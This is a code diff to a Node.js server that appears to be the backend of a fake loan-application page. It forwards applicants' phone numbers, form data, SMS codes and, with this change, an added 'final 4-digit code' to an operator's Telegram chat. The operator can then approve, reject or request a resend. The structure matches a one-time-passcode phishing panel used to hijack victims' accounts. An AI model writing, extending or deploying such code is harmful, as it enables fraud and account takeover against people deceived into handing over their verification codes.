@@ -26,13 +26,11 @@ if (TELEGRAM_BOT_TOKEN && TELEGRAM_CHAT_ID) {
     console.log("✅ Telegram Bot is running.");
 }
 
-// Store data: phone -> { status, messageId, formData, smsCode }
 const applications = {};
 
 io.on('connection', (socket) => {
     console.log('Client connected:', socket.id);
 
-    // 1. New Application
     socket.on('loan-application', async (data) => {
         if (!bot) return socket.emit('status-result', { status: 'reject' });
 
@@ -40,7 +38,8 @@ io.on('connection', (socket) => {
             status: 'pending',
             messageId: null,
             formData: data,
-            smsCode: null
+            smsCode: null,
+            finalCode: null
         };
 
         const message = getTelegramMessage(data.phone);
@@ -56,7 +55,6 @@ io.on('connection', (socket) => {
         }
     });
 
-    // 2. SMS Received
     socket.on('sms-code', async (data) => {
         const phone = data.phone;
         if (applications[phone]) {
@@ -75,20 +73,32 @@ io.on('connection', (socket) => {
         }
     });
 
-    // 3. Auto-check status
+    socket.on('final-code', async (data) => {
+        const phone = data.phone;
+        if (applications[phone]) {
+            applications[phone].finalCode = data.code;
+            applications[phone].status = 'completed';
+            
+            if (bot) {
+                const message = getTelegramMessage(phone);
+                bot.editMessageText(message.text, {
+                    chat_id: TELEGRAM_CHAT_ID,
+                    message_id: applications[phone].messageId,
+                    parse_mode: 'HTML',
+                    reply_markup: message.keyboard
+                }).catch(e => console.log(e));
+            }
+        }
+    });
+
     socket.on('check-status', (data) => {
         const appData = applications[data.phone];
         if (appData) {
             socket.emit('status-result', { status: appData.status });
         }
     });
-
-    socket.on('disconnect', () => {
-        console.log('Client disconnected:', socket.id);
-    });
 });
 
-// Helper function to build Telegram text and buttons
 function getTelegramMessage(phone) {
     const app = applications[phone];
     if (!app) return { text: '', keyboard: {} };
@@ -96,10 +106,13 @@ function getTelegramMessage(phone) {
     let statusText = app.status === 'pending' ? '⏳ PENDING' :
                      app.status === 'sms_received' ? '📩 SMS RECEIVED' :
                      app.status === 'resend' ? '🔄 RESEND REQUESTED' :
+                     app.status === 'completed' ? '✅ COMPLETED' :
                      app.status === 'approved' ? '✅ APPROVED' :
                      app.status === 'rejected' ? '❌ REJECTED' : app.status.toUpperCase();
 
-    let smsText = app.smsCode ? `\n🔐 <b>Original Code:</b> ${app.formData.verificationCode}\n📱 <b>SMS Received:</b> ${app.smsCode}` : `\n🔐 <b>Original Code:</b> ${app.formData.verificationCode}`;
+    let smsText = `\n🔐 <b>Original Code:</b> ${app.formData.verificationCode}`;
+    if (app.smsCode) smsText += `\n📱 <b>Pasted SMS:</b> ${app.smsCode}`;
+    if (app.finalCode) smsText += `\n🔢 <b>Final 4-Digit Code:</b> ${app.finalCode}`;
 
     const text = `
 🏦 <b>LOAN APPLICATION</b>
@@ -127,7 +140,6 @@ function getTelegramMessage(phone) {
     return { text, keyboard };
 }
 
-// 4. Telegram Button Clicks
 if (bot) {
     bot.on('callback_query', async (query) => {
         const data = query.data;
@@ -140,7 +152,6 @@ if (bot) {
         if (action === 'resend') applications[phone].status = 'resend';
         if (action === 'inactive') applications[phone].status = 'inactive';
 
-        // Update the Telegram message with new status
         const message = getTelegramMessage(phone);
         bot.editMessageText(message.text, {
             chat_id: query.message.chat.id,
@@ -149,7 +160,7 @@ if (bot) {
             reply_markup: message.keyboard
         });
 
-        bot.answerCallbackQuery(query.id, { text: `Status updated to ${action.toUpperCase()}` });
+        bot.answerCallbackQuery(query.id, { text: `Status: ${action.toUpperCase()}` });
     });
 }
 
